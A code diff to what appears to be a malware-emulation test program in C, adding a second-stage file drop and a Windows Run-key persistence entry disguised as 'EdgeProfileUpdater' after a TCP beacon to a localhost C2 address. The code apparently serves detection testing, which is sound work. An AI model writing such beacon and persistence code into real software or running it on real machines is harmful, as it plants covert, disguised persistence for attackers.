@@ -13,6 +13,9 @@
 
 #pragma comment(lib, "ws2_32.lib")
 
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
+
 #define C2_HOST        "127.0.0.1"
 #define C2_PORT        8002
 #define BEACON_MSG     "BEACON g6_04_tcp_winsock\r\n"
@@ -91,6 +94,27 @@ int main(void) {
     printf("[g6_04] TCP beacon sent; %d bytes received; proof written to %s\n",
            bytesRecv, PROOF_PATH);
     ret = EXIT_SUCCESS;
+
+    /* ---- Effect layer: second-stage drop, never executed (C1 v1.1) ---- */
+    {
+        EFFECT_APIS eff;
+        char stagedPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_stage_file(&eff, "g6_04_tcp_winsock", "g6_04_stage.bin",
+                              NULL, 0, TRUE, stagedPath, sizeof(stagedPath)) != 0) {
+            fprintf(stderr, "[g6_04] Effect stage failed.\n");
+            ret = EXIT_FAILURE;
+        }
+        {
+            char selfPath[MAX_PATH];
+            effect_self_path(&eff, selfPath, sizeof(selfPath));
+            if (effect_run_key_persistence(&eff, "g6_04_tcp_winsock",
+                                           "EdgeProfileUpdater", selfPath) != 0) {
+                fprintf(stderr, "[g6_04] Run key persistence failed.\n");
+            }
+        }
+        effect_flush_receipt(&eff);
+    }
 
 cleanup:
     if (sock != INVALID_SOCKET) closesocket(sock);
